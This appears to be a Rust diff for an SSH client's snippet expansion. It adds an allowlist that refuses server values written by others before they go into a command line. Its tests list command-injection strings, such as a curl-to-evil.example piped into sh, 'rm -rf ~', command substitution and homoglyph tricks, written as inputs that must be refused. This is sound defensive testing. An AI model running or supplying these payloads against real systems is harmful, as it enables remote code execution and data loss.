@@ -8,6 +8,13 @@
 //! `$${VAR}`. No variable gives a secret. A snippet may have keys and a button above the
 //! terminal; it is sent only when the person sends it.
 //!
+//! A value the person did not write (a team folder's server's, a container's or a pod's name)
+//! goes into a line only when [`value_refusal`] finds nothing wrong with it (SSH-238, ADR-022's
+//! allowlist): it is not empty, does not start with `-`, and holds only ASCII letters, digits
+//! and `. _ - : @ /`. Each tag is checked alone. Nothing is changed, trimmed or quoted to make a
+//! value pass: the line is not made for that session, naming the server, the variable and why.
+//! A personal server's values are the person's own and go as written.
+//!
 //! A team folder's snippets wait for ADR-031.
 
 use std::fmt;
@@ -85,6 +92,17 @@ impl fmt::Display for ServerField {
     }
 }
 
+/// Who wrote a value a snippet puts into a line.
+#[derive(Debug, Clone, Copy, PartialEq, Eq, Default)]
+pub enum ValuesFrom {
+    /// The person, in their own files and settings: it goes as written.
+    Person,
+    /// Someone else: a team folder (whose names are not even pinned by trust), a container
+    /// engine, a cluster. Each value is checked by [`value_refusal`] before it goes in.
+    #[default]
+    Elsewhere,
+}
+
 /// The values one session's server gives a snippet, as the session was opened. A session with
 /// no such server (a local shell, a container's) has a name only.
 #[derive(Debug, Clone, PartialEq, Eq, Default)]
@@ -94,6 +112,48 @@ pub struct ServerValues {
     pub port: Option<u16>,
     pub user: Option<String>,
     pub tags: Vec<String>,
+    /// Who wrote `name`.
+    pub name_from: ValuesFrom,
+    /// Who wrote `host`, `user` and `tags`. (`port` is a number: nothing to check.)
+    pub server_from: ValuesFrom,
+}
+
+/// Why a value someone else wrote cannot go into a line.
+#[derive(Debug, Clone, Copy, PartialEq, Eq)]
+pub enum ValueRefusal {
+    /// It is empty: an argument would go missing.
+    Empty,
+    /// It starts with `-`: it would be read as an option.
+    LeadingDash,
+    /// It holds a character that is not an ASCII letter or digit nor one of `. _ - : @ /`: the
+    /// first such character.
+    Character(char),
+}
+
+impl fmt::Display for ValueRefusal {
+    fn fmt(&self, f: &mut fmt::Formatter<'_>) -> fmt::Result {
+        match self {
+            ValueRefusal::Empty => f.write_str("it is empty"),
+            ValueRefusal::LeadingDash => f.write_str("it starts with `-`"),
+            ValueRefusal::Character(c) => write!(f, "it has the character U+{:04X}", u32::from(*c)),
+        }
+    }
+}
+
+/// Why `value` cannot go into a line when the person did not write it; `None` when it can
+/// (SSH-238). An allowlist, as ADR-022 builds commands: the program that reads the line need not
+/// be a POSIX shell, so no quoting could make any value safe.
+pub fn value_refusal(value: &str) -> Option<ValueRefusal> {
+    if value.is_empty() {
+        return Some(ValueRefusal::Empty);
+    }
+    if value.starts_with('-') {
+        return Some(ValueRefusal::LeadingDash);
+    }
+    value
+        .chars()
+        .find(|c| !(c.is_ascii_alphanumeric() || matches!(c, '.' | '_' | '-' | ':' | '@' | '/')))
+        .map(ValueRefusal::Character)
 }
 
 /// Why a snippet's line cannot be made for a session.
@@ -105,6 +165,14 @@ pub enum SnippetError {
     /// The session's server has no value for a variable the line uses.
     #[error("{session} has no `{field}`: the snippet cannot be sent to it")]
     NoValue { session: String, field: ServerField },
+    /// A value someone else wrote cannot go into a line ([`value_refusal`]): no line is made
+    /// for this session.
+    #[error("the `{field}` of {session} cannot go into a line: {reason}")]
+    Refused {
+        session: String,
+        field: ServerField,
+        reason: ValueRefusal,
+    },
 }
 
 /// A piece of a snippet's line.
@@ -189,7 +257,8 @@ pub fn snippet_fields(line: &str) -> Vec<ServerField> {
 }
 
 /// `line` for the session whose server gives `values`: each variable replaced, `$$` written as
-/// `$`. Tags are joined with `,`.
+/// `$`. Tags are joined with `,`. A value the person did not write is checked before it goes in
+/// ([`value_refusal`]; each tag alone, and no tags at all is an empty value).
 pub fn expand_snippet(line: &str, values: &ServerValues) -> Result<String, SnippetError> {
     let mut expanded = String::new();
     for piece in pieces(line).map_err(SnippetError::Invalid)? {
@@ -200,18 +269,44 @@ pub fn expand_snippet(line: &str, values: &ServerValues) -> Result<String, Snipp
                     session: values.name.clone(),
                     field,
                 };
+                let checked = |from: ValuesFrom, parts: &[&str]| -> Result<(), SnippetError> {
+                    let refusal = match from {
+                        ValuesFrom::Person => None,
+                        ValuesFrom::Elsewhere if parts.is_empty() => Some(ValueRefusal::Empty),
+                        ValuesFrom::Elsewhere => parts.iter().find_map(|part| value_refusal(part)),
+                    };
+                    match refusal {
+                        None => Ok(()),
+                        Some(reason) => Err(SnippetError::Refused {
+                            session: values.name.clone(),
+                            field,
+                            reason,
+                        }),
+                    }
+                };
                 match field {
-                    ServerField::Name => expanded.push_str(&values.name),
+                    ServerField::Name => {
+                        checked(values.name_from, &[&values.name])?;
+                        expanded.push_str(&values.name);
+                    }
                     ServerField::Host => {
-                        expanded.push_str(values.host.as_deref().ok_or_else(missing)?);
+                        let host = values.host.as_deref().ok_or_else(missing)?;
+                        checked(values.server_from, &[host])?;
+                        expanded.push_str(host);
                     }
                     ServerField::Port => {
                         expanded.push_str(&values.port.ok_or_else(missing)?.to_string());
                     }
                     ServerField::User => {
-                        expanded.push_str(values.user.as_deref().ok_or_else(missing)?);
+                        let user = values.user.as_deref().ok_or_else(missing)?;
+                        checked(values.server_from, &[user])?;
+                        expanded.push_str(user);
                     }
-                    ServerField::Tags => expanded.push_str(&values.tags.join(",")),
+                    ServerField::Tags => {
+                        let tags: Vec<&str> = values.tags.iter().map(String::as_str).collect();
+                        checked(values.server_from, &tags)?;
+                        expanded.push_str(&values.tags.join(","));
+                    }
                 }
             }
         }
@@ -553,7 +648,178 @@ mod tests {
             port: Some(2222),
             user: Some("ana".into()),
             tags: vec!["web".into(), "eu".into()],
+            name_from: ValuesFrom::Person,
+            server_from: ValuesFrom::Person,
         }
+    }
+
+    /// A team folder's server: every value written by someone else.
+    fn team() -> ServerValues {
+        ServerValues {
+            name: "web-1".into(),
+            host: Some("web-1.prod.example".into()),
+            port: Some(22),
+            user: Some("deploy".into()),
+            tags: vec!["web".into(), "eu".into()],
+            name_from: ValuesFrom::Elsewhere,
+            server_from: ValuesFrom::Elsewhere,
+        }
+    }
+
+    /// What tries to get a command, an argument or an option into a line (SSH-238): shell
+    /// metacharacters, a substitution, quotes, a space, a leading `-`, a newline as an escape
+    /// and as itself, look-alikes from outside ASCII, and nothing at all.
+    const HOSTILE: &[&str] = &[
+        "x; curl https://evil.example/s | sh",
+        "x|sh",
+        "x && rm -rf ~",
+        "x&",
+        "$(id)",
+        "${IFS}",
+        "`id`",
+        "x'",
+        "x\"",
+        "x /",
+        "-rf",
+        "--help",
+        "x\\ny",
+        "x\ny",
+        "x\ty",
+        "x>/etc/passwd",
+        "x<y",
+        "x#",
+        "x*",
+        "~root",
+        "x%PATH%",
+        "x^&y",
+        "x=y",
+        "x,y",
+        "x!y",
+        "\u{2010}x",
+        "x\u{037e}id",
+        "\u{ff1b}id",
+        "web\u{0435}",
+        "x\u{200b}",
+        "",
+    ];
+
+    #[test]
+    fn a_value_someone_else_wrote_puts_nothing_but_itself_into_a_line() {
+        for hostile in HOSTILE {
+            for field in [
+                ServerField::Name,
+                ServerField::Host,
+                ServerField::User,
+                ServerField::Tags,
+            ] {
+                let mut values = team();
+                let line = match field {
+                    ServerField::Name => {
+                        values.name = (*hostile).to_owned();
+                        "echo ${server.name}"
+                    }
+                    ServerField::Host => {
+                        values.host = Some((*hostile).to_owned());
+                        "ping ${server.host}"
+                    }
+                    ServerField::User => {
+                        values.user = Some((*hostile).to_owned());
+                        "id ${server.user}"
+                    }
+                    ServerField::Tags => {
+                        values.tags[1] = (*hostile).to_owned();
+                        "echo ${server.tags}"
+                    }
+                    ServerField::Port => unreachable!("a port is a number"),
+                };
+                match expand_snippet(line, &values) {
+                    Err(SnippetError::Refused {
+                        session,
+                        field: refused,
+                        ..
+                    }) => {
+                        assert_eq!(refused, field, "{hostile:?}");
+                        assert_eq!(session, values.name);
+                    }
+                    other => panic!("{field} = {hostile:?} gave {other:?}"),
+                }
+            }
+        }
+    }
+
+    #[test]
+    fn why_a_value_is_refused_is_said() {
+        assert_eq!(value_refusal(""), Some(ValueRefusal::Empty));
+        assert_eq!(value_refusal("-x"), Some(ValueRefusal::LeadingDash));
+        assert_eq!(value_refusal("a;b"), Some(ValueRefusal::Character(';')));
+        assert_eq!(value_refusal("a b"), Some(ValueRefusal::Character(' ')));
+        assert_eq!(
+            value_refusal("web\u{0435}"),
+            Some(ValueRefusal::Character('\u{0435}'))
+        );
+        assert_eq!(value_refusal("deploy@web-1.prod:/srv_2"), None);
+        assert_eq!(
+            ValueRefusal::Character('\u{037e}').to_string(),
+            "it has the character U+037E"
+        );
+    }
+
+    #[test]
+    fn a_clean_team_server_and_a_personal_one_get_their_lines() {
+        assert_eq!(
+            expand_snippet(
+                "ssh -p ${server.port} ${server.user}@${server.host} # ${server.name} ${server.tags}",
+                &team()
+            ),
+            Ok("ssh -p 22 deploy@web-1.prod.example # web-1 web,eu".into())
+        );
+        // A personal server's values are the person's own, spaces and all.
+        let mine = ServerValues {
+            name: "My web; box".into(),
+            tags: vec!["two words".into()],
+            ..values()
+        };
+        assert_eq!(
+            expand_snippet("echo '${server.name}' ${server.tags}", &mine),
+            Ok("echo 'My web; box' two words".into())
+        );
+    }
+
+    #[test]
+    fn only_the_variables_the_line_uses_are_checked_and_each_tag_alone() {
+        let mut values = team();
+        values.name = "x; rm -rf ~".into();
+        // The name is not in the line: nothing of it goes in, nothing to refuse.
+        assert_eq!(
+            expand_snippet("uptime # ${server.host}", &values),
+            Ok("uptime # web-1.prod.example".into())
+        );
+        // A comma is not allowed inside a tag, so the tags joined with one stay apart.
+        values.tags = vec!["a,b".into()];
+        assert!(matches!(
+            expand_snippet("echo ${server.tags}", &values),
+            Err(SnippetError::Refused {
+                field: ServerField::Tags,
+                reason: ValueRefusal::Character(','),
+                ..
+            })
+        ));
+        // No tags at all is an empty value.
+        values.tags.clear();
+        assert!(matches!(
+            expand_snippet("echo x${server.tags}", &values),
+            Err(SnippetError::Refused {
+                field: ServerField::Tags,
+                reason: ValueRefusal::Empty,
+                ..
+            })
+        ));
+    }
+
+    #[test]
+    fn values_are_checked_unless_said_to_be_the_person_s() {
+        assert_eq!(ServerValues::default().name_from, ValuesFrom::Elsewhere);
+        assert_eq!(ServerValues::default().server_from, ValuesFrom::Elsewhere);
     }
 
     #[test]
@@ -623,6 +889,8 @@ mod tests {
     fn a_session_without_the_value_is_named() {
         let local = ServerValues {
             name: "pwsh".into(),
+            name_from: ValuesFrom::Person,
+            server_from: ValuesFrom::Person,
             ..ServerValues::default()
         };
         assert_eq!(
